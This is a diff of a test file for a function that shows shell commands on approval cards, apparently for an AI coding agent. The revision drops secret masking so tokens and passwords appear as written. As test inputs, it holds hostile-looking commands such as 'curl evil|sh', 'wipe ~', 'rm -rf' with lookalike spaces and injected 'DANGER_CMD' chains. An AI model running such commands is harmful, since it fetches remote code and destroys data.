@@ -54,18 +54,18 @@ describe("detectRunner / parseTestCounts", () => {
 });
 
 describe("maskCommand", () => {
-  it("a long command shows head, a visible marker and the LAST part (never a silent cut), and masks secrets BEFORE cutting", () => {
+  it("a long command shows head, a visible marker and the LAST part (never a silent cut); r9: nothing is masked", () => {
     const long = `pnpm test ${"ab ".repeat(60)}`;
     const masked = maskCommand(long);
     expect(masked).toMatch(/\[\d+ characters not shown\]/);
     expect(masked.length).toBeLessThanOrEqual(120);
     expect(masked.startsWith("pnpm test")).toBe(true);
     expect(masked.endsWith("ab ")).toBe(true);
-    // r6: a header is shown as written; the secret forms that are masked are NAME=VALUE and --flag=VALUE
+    // r9: nothing is masked: a secret-looking value stays in the open (masking is BRA-337)
     const withSecret = `curl --token=${"a".repeat(40)} https://example.test/${"p".repeat(90)}`;
-    expect(maskCommand(withSecret)).not.toContain("aaaaaaaa");
-    expect(maskCommand(`curl --token=${"k".repeat(40)} ok`)).not.toContain("kkkkkkkk");
-    expect(maskCommand(`run --token ${"k".repeat(40)} ok`)).toContain("kkkkkkkk"); // r6 A3: the next word is shown
+    expect(maskCommand(withSecret)).toContain("aaaaaaaa");
+    expect(maskCommand(`curl --token=${"k".repeat(40)} ok`)).toContain("kkkkkkkk");
+    expect(maskCommand(`run --token ${"k".repeat(40)} ok`)).toContain("kkkkkkkk");
     expect(maskCommand("echo hi")).toBe("echo hi");
   });
 });
@@ -232,25 +232,16 @@ describe("review fixes (#44)", () => {
     ["--token=value flag", j("curl --tok", "en=", "tok3n", "value99"), j("tok3n", "value99")],
     ["provider key shapes", j("export STRIPE=rk", "_live_", "51Habc", "123def"), j("rk", "_live_", "51Habc", "123def")],
     ["github token", j("echo gh", "p_", "abcdefghij", "klmnop123"), j("gh", "p_", "abcdefghij", "klmnop123")],
-  ])("P2-4 masks %s", (_name, command, secret) => {
+  ])("P2-4 (r9) shows %s as written", (_name, command, secret) => {
     const masked = maskCommand(command);
-    // r6 (A1/A3): only NAME=VALUE and --flag=VALUE are masked. Every other form below is shown as written (a secret in the open is better than hidden code).
-    const SHOWN_R6 = new Set(["URL password", "URL token as user", "Basic authorization", "token authorization", "x-api-key header", "mysql -p<password>", "curl -u user:pass", "--password flag", "provider key shapes", "github token", "PGPASSWORD env", "quoted secret env"]); // r7: PGPASSWORD is one non-secret part (C3); a quoted value is not an unquoted assignment (C1)
-    if (SHOWN_R6.has(_name)) { expect(masked, masked).toBe(showText(command)); expect(masked).toContain(secret); return; }
-    expect(masked, masked).not.toContain(secret);
-    expect(masked).toContain("«redacted»");
+    expect(masked, masked).toBe(showText(command));
+    expect(masked).toContain(secret);
   });
 
   it("P2-4 harmless commands are left alone", () => {
     for (const c of ["mkdir -p build/out", "pnpm test -- --reporter=dot", "git commit -m 'fix the -p flag'", "ls -la", "node scripts/build.js --watch"]) expect(maskCommand(c)).toBe(c);
   });
 
-  it("P3-1 masking sees the WHOLE command before anything is cut (a secret after a long blob is not half-leaked)", () => {
-    const masked = maskCommand(`X=${"b".repeat(1_975)} TOKEN=s3cr3tTokenValue-with-more-than-thirty-two-characters`);
-    expect(masked).not.toContain("s3cr3t");
-    const masked2 = maskCommand(`curl ${"b".repeat(1_990)} --password=s3cr3tpassword`);
-    expect(masked2).not.toContain("s3cr3t");
-  });
 
   it("P3-2 control, ANSI and bidi characters are shown as visible escapes, in paths and commands", () => {
     const s = new TurnLog().summaryFor({ kind: "edit", toolCallId: "e", title: "Edit", locations: [], content: [diff("src/\x1b[2J\x1b[31mok‮gnp.ts", null, "x\n")] });
@@ -380,14 +371,14 @@ describe("review fixes (#47 round 2: ORTA 1-4)", () => {
     const text = renderApprovalSummary(new TurnLog().summaryFor({ kind: "edit", toolCallId: "p4", content: [diff("src/a.ts", "a\n", "b\n")] }));
     expect(text).toMatch(/Warning: a file in this preview/);
   });
-  it("ORTA-4: quoted -p, separate-argument -p / -a for known tools, --passphrase", () => {
+  it("ORTA-4 (r9): quoted -p, separate-argument -p / -a for known tools, --passphrase: all shown as written", () => {
     const pw = fakeSecret("S3", "cretXYZ");
     // r6 (A1/A3): the separate-word forms are shown; only `--passphrase=VALUE` (S2) is masked
     for (const c of [`mysql -p'${pw}'`, `mysql -u root -p ${pw}`, `sshpass -p ${pw} ssh host`, `redis-cli -a ${pw} ping`, `gpg --passphrase ${pw} -d f`]) {
       expect(maskCommand(c), c).toBe(showText(c));
     }
     expect(maskCommand(`gpg --passphrase=${pw} -d f`)).toBe(showText(`gpg --passphrase=${pw} -d f`)); // r8 D1: gpg is not on the S2 allow-list: shown
-    expect(maskCommand(`curl --passphrase=${pw} x`)).toBe("curl --passphrase=«redacted» x");
+    expect(maskCommand(`curl --passphrase=${pw} x`)).toBe(showText(`curl --passphrase=${pw} x`)); // r9: shown
   });
   it("ORTA-4: `set` forms of npm config / aws configure", () => {
     const v = fakeSecret("abc", "SECRET9");
@@ -402,13 +393,13 @@ describe("review fixes (#47 round 2: ORTA 1-4)", () => {
     expect(maskCommand(`echo ＰＡＳＳＷＯＲＤ=${v} run`)).toContain(v);
     expect(maskCommand(`curl -u:${v} https://x.test`)).toContain(v);
   });
-  it("ORTA-4: cookies", () => {
+  it("ORTA-4 (r9): cookies are shown as written", () => {
     const v = fakeSecret("sess", "ion9Z9");
     // r6: a cookie header, -b and a separate --cookie word are shown; `--cookie=VALUE` (S2) is masked
     expect(maskCommand(`curl -H 'Cookie: session=${v}' https://x.test`)).toContain(v);
     expect(maskCommand(`curl -b "sid=${v}" https://x.test`)).toContain(v);
     expect(maskCommand(`curl --cookie sid=${v} https://x.test`)).toContain(v);
-    expect(maskCommand(`curl --cookie=${v} https://x.test`)).toBe("curl --cookie=«redacted» https://x.test");
+    expect(maskCommand(`curl --cookie=${v} https://x.test`)).toBe(showText(`curl --cookie=${v} https://x.test`)); // r9: shown
   });
   it("reviewer: -P (port) does not hide the real -p password", () => {
     const pw = ["hunter", "2xyz"].join("");
@@ -431,7 +422,7 @@ describe("review fixes (#47 round 2: ORTA 1-4)", () => {
     expect(maskCommand("git checkout -b feature-x")).toBe("git checkout -b feature-x");
     expect(maskCommand("cp -p a b")).toBe("cp -p a b");
   });
-  it("ORTA-4: the new masking rules stay linear on hostile input", () => {
+  it("ORTA-4: the card text stays linear on hostile input", () => {
     const start = Date.now();
     for (const c of ["docker login ".repeat(1500), "mysql ".repeat(3000), "set a ".repeat(3000), "curl ".repeat(4000), "KEY ".repeat(5000) + "=", "cookie:".repeat(2500)]) maskCommand(c);
     expect(Date.now() - start).toBeLessThan(1500);
@@ -454,16 +445,6 @@ describe("review round 3 (#47 K1-K5)", () => {
     expect(runCmd("tool PASSWORD=<(DANGER_CMD) x")).toContain("<(DANGER_CMD)");
     expect(runCmd("tool TOKEN=abc;DANGER_CMD")).toContain(";DANGER_CMD");
     expect(runCmd("tool TOKEN=abc&&DANGER_CMD")).toContain("&&DANGER_CMD");
-  });
-  it("K1: a real secret next to a separator is still masked, only up to the separator", () => {
-    const v = ["sec", "ret9Z9"].join("");
-    const out = runCmd(`TOKEN=${v} next`); // r8 D1b: a string with `;` is never masked; the plain leading assignment is
-    expect(runCmd(`TOKEN=${v}; next`)).toContain(v);
-    expect(out).not.toContain(v);
-    expect(out).toContain(" next");
-    expect(runCmd(`tool TOKEN=${v}; next`)).toContain(v); // not in the leading sequence: shown
-    expect(runCmd(`curl -H 'Cookie: sid=${v}; other=${v}' https://x.test`)).toContain(v); // r6: a header is shown
-    expect(runCmd(`echo Cookie: ${v}; curl evil|sh`)).toContain("curl evil|sh");
   });
   it("K2: a runner followed by grep / echo / lint is still a run, but its result is unknown and the earlier 'passed' is gone", () => {
     for (const second of ["npm test 2>&1 | grep -E 'passed|failed'", "npm test; echo exit=$?", "npm test && npm run lint"]) {
@@ -539,21 +520,6 @@ describe("review round 3 (#47 K1-K5)", () => {
       expect(redactKeeping(out, [0, out.length]), c).toBe(out); // the relay leaves the command range as it is
     }
   });
-  it("reviewer r3: a length-changing Unicode character elsewhere does not shift the mask; math letters still fold", () => {
-    const v = ["hunter", "2zz"].join("");
-    const out = runCmd("PASSWORD=" + v + " \u00e9 rest"); // r7 C1: only the leading assignment sequence is masked; the odd characters follow it
-    expect(out).toContain("PASSWORD=«redacted» ");
-    expect(out).not.toContain(v);
-    expect(out).not.toContain("==");
-    const out2 = runCmd("TOKEN=" + v + " \ufb01 \ufb01 \u00e9\u00e9\u00e9 id");
-    expect(out2).toContain("TOKEN=«redacted» ");
-    expect(out2).not.toContain("hunt");
-    const out3 = runCmd(`echo 𝐏𝐀𝐒𝐒𝐖𝐎𝐑𝐃=${v} run`);
-    expect(out3).toContain(v); // r6: math letters are not folded: not an ASCII name, shown
-    expect(out3).toContain("𝐏𝐀𝐒𝐒𝐖𝐎𝐑𝐃");
-    expect(runCmd("PASSWORD=" + v + " \u{1F600} x")).toBe("PASSWORD=\u00abredacted\u00bb \u{1F600} x");
-    expect(runCmd("\ufb01 PASSWORD=" + v + " x")).toBe("\ufb01 PASSWORD=" + v + " x"); // after a first word: shown as written
-  });
   it("reviewer r3: -p / -pX flags of ordinary tools and --skip-auth are not secrets", () => {
     expect(runCmd("cp -pR a b")).toBe("cp -pR a b");
     expect(runCmd("ls -pa")).toBe("ls -pa");
@@ -562,7 +528,7 @@ describe("review round 3 (#47 K1-K5)", () => {
     expect(runCmd(`tool --client-secret ${v} x`)).toContain(v); // r6 A3: separate words are shown
     expect(runCmd(`mysql -u root -p${v} db`)).toContain(v);
     expect(runCmd(`7z a x.7z -p${v} dir`)).toContain(v);
-    expect(runCmd(`curl --client-secret=${v} x`)).toBe("curl --client-secret=«redacted» x");
+    expect(runCmd(`curl --client-secret=${v} x`)).toBe(`curl --client-secret=${v} x`); // r9: shown
   });
   it("reviewer r3: invisible lookalike spaces are shown as escapes", () => {
     for (const ch of ["ㅤ", "⠀", " ", "　", "ᅟ"]) expect(runCmd(`r${ch}m -rf x`), JSON.stringify(ch)).not.toContain(ch);
@@ -598,23 +564,23 @@ describe("round 4 · A: structure-keeping masking", () => {
   it("B3: a quote glued to a key word is not a header: nothing after the separator is hidden", () => {
     for (const c of ["echo 'zz'cookie: abc; wipe ~", "echo \"zz\"Cookie: a; wipe ~"]) expect(m(c).text, c).toContain("wipe ~");
   });
-  it("A2: a flag masks exactly the ONE word after it; a word with a substitution is never masked; the command name never", () => {
+  it("A2 (r9): a flag, a word with a substitution and the command name are all shown as written", () => {
     expect(m("tool --token abc def").text).toBe("tool --token abc def"); // r6 A3: no word is masked as "the next word"
-    expect(m("curl --token=abc def").text).toBe("curl --token=«redacted» def");
+    expect(m("curl --token=abc def").text).toBe("curl --token=abc def"); // r9: shown
     for (const c of ["tool --token $(id) x", "tool --token `id` x", "tool --token ${X:-y} x", "tool --token $((1+2)) x", "tool TOKEN=\"$(id)\" x", "tool --token <(id) x"]) expect(m(c).text, c).toBe(shown(c));
     const longName = "deploy-production-environment-now-token-long-name-aaaa";
     expect(stripPieces(m(`${longName} --fast`).text)).toBe(`${longName} --fast`);
     expect(stripPieces(maskCommandFull(`TOKEN=abc sudo -n ${longName} x`).text)).toContain(longName);
   });
-  it("A3: a command that does not parse cleanly is shown raw with a warning flag, nothing masked", () => {
+  it("A3 (r9): a command that does not parse cleanly is shown raw like every other command: no flag, no warning line", () => {
     for (const c of ["echo \"abc --token x; wipe ~", "echo 'abc --token x; wipe ~", "echo $(id --token x", "echo `id --token x", "cat <<EOF\n--token x\nEOF"]) {
       const r = m(c);
-      expect(r.unparsed, c).toBe(true);
       expect(r.text, c).toBe(shown(c));
+      expect(Object.keys(r), c).not.toContain("unparsed");
     }
-    expect(m("echo ok").unparsed).toBeFalsy();
     const card = renderApprovalSummary(new TurnLog().summaryFor({ kind: "execute", toolCallId: "u", title: "x", rawInput: { command: "echo \"oops --token x" } }));
-    expect(card).toMatch(/could not be parsed/);
+    expect(card).not.toMatch(/could not be parsed/);
+    expect(card).toContain("echo \"oops --token x");
   });
   it("A6: a limit never drops text silently: head + visible marker + LAST part, and a warning line", () => {
     const c = `ls${" ".repeat(20_000)}; wipe ~`;
@@ -665,7 +631,7 @@ describe("round 4 · A: structure-keeping masking", () => {
   it("reviewer r4: the card keeps the stale line and both warnings; if it must shrink, the command shrinks (visibly), in every language", () => {
     const longCommand = `${"x".repeat(60)} … [250 characters not shown] … ${"y".repeat(30)}`;
     const summary: ApprovalSummary = {
-      request: { kind: "command", command: longCommand, unparsed: true, truncated: true },
+      request: { kind: "command", command: longCommand, truncated: true },
       applied: { files: 12, added: 1234, removed: 567, paths: [], more: 0 },
       test: { state: "ran", run: { status: "passed", runner: "vitest", command: "npx vitest run src/some/long/folder/name.test.ts", passed: 123, failed: 0 }, stale: true },
     };
@@ -712,15 +678,13 @@ describe("round 4 · A: structure-keeping masking", () => {
     }
     expect(Date.now() - started).toBeLessThan(5000);
   });
-  it("regression ban: ordinary secrets are still masked", () => {
+  it("r9: ordinary secrets are shown as written too (masking is BRA-337)", () => {
     const s = ["ab", "c123"].join("");
     // r6: only the two forms stay masked; the rest of the old list is shown as written (a secret in the open is better than hidden code)
     for (const c of [`tool --token ${s}`, `mysql -p ${s}`, `curl -H "Authorization: Bearer ${s}" x`, `curl -H 'Authorization: Bearer ${s}' x`, `echo Authorization: Bearer ${s}`, `curl -H "Cookie: a=${s}" x`, `echo Cookie: a=${s}`, `curl https://user:${s}@host.example/x`, `mysql -p${s} db`, `curl -u me:${s} x`, `npm config set //r/:_authToken ${s}`, `tool ＰＡＳＳＷＯＲＤ=${s} x`]) {
       expect(m(c).text, c).toBe(shown(c));
     }
-    for (const c of [`PASSWORD=${s} cmd`, `curl --password=${s}`]) expect(m(c).text, c).not.toContain(s);
-    expect(m(`curl --token=${s}`).text).toBe("curl --token=«redacted»");
-    expect(m(`PASSWORD=${s} cmd`).text).toBe("PASSWORD=«redacted» cmd");
+    for (const c of [`PASSWORD=${s} cmd`, `curl --password=${s}`, `curl --token=${s}`]) expect(m(c).text, c).toBe(shown(c));
   });
   it("tables of both round-3 reports: nothing that runs is hidden", () => {
     const table: Array<[string, string]> = [
@@ -732,39 +696,18 @@ describe("round 4 · A: structure-keeping masking", () => {
     ];
     for (const [c, mustShow] of table) expect(m(c).text, c).toContain(mustShow);
   });
-  it("property: over 2000 random commands, everything outside «redacted» is the original in order, and every operator and command name is shown as it was", () => {
+  it("property (r9): over 2400 random commands, the card text is exactly the original as the card writes it", () => {
     let seed = 20261205;
     const rnd = () => { seed = (seed + 0x6d2b79f5) | 0; let t = Math.imul(seed ^ (seed >>> 15), 1 | seed); t = (t + Math.imul(t ^ (t >>> 7), 61 | t)) ^ t; return ((t ^ (t >>> 14)) >>> 0) / 4294967296; };
     const pick = <T,>(a: T[]): T => a[Math.floor(rnd() * a.length)];
     const frags = ["echo", "ls", "curl", "wipe", "--token", "-p", "abc", "S3cret", "Cookie:", "Authorization:", "Bearer", "PASSWORD=x", "TOKEN=", "'a b'", "\"c d\"", "\"$(id)\"", "$(id)", "`id`", "a=b", "https://u:p@host.com/x", "mysql", "docker", "login", "-H", "'Cookie: a=b'", "＂", "；", "\\;", "#c", ";", "&&", "||", "|", "&", "(", ")", ">", "<", "2>&1", "\n", "'", "\"", "$(", "${X}", "sudo", "env", "set", "key", "--password=z", "-u", "me:pw", "x​y", "\\", "$'q'"];
     const seps = [" ", " ", "  ", "\t", ""];
-    let parsedCount = 0;
     for (let n = 0; n < 2400; n++) {
       const len = 1 + Math.floor(rnd() * 9);
       let cmd = "";
       for (let i = 0; i < len; i++) cmd += pick(frags) + pick(seps);
-      const out = stripPieces(maskCommandFull(cmd).text);
-      const parsed = parseShell(cmd);
-      const original = stripPieces(showText(cmd));
-      let pos = 0;
-      for (const piece of out.split("«redacted»")) {
-        const at = original.indexOf(piece, pos);
-        expect(at, JSON.stringify(cmd)).toBeGreaterThanOrEqual(0);
-        pos = at + piece.length;
-      }
-      if (!parsed.ok) { expect(out, JSON.stringify(cmd)).toBe(original); continue; }
-      parsedCount++;
-      let at = 0;
-      for (const tok of parsed.toks) {
-        if (tok.type === "comment") continue;
-        const want = stripPieces(showText(cmd.slice(tok.start, tok.end)));
-        if (tok.type === "word" && !tok.isCommandName) continue;
-        const found = out.indexOf(want, at);
-        expect(found, `${JSON.stringify(cmd)} :: ${JSON.stringify(want)}`).toBeGreaterThanOrEqual(0);
-        at = found + want.length;
-      }
+      expect(maskCommandFull(cmd).text, JSON.stringify(cmd)).toBe(showText(cmd));
     }
-    expect(parsedCount).toBeGreaterThan(200);
   });
 });
 
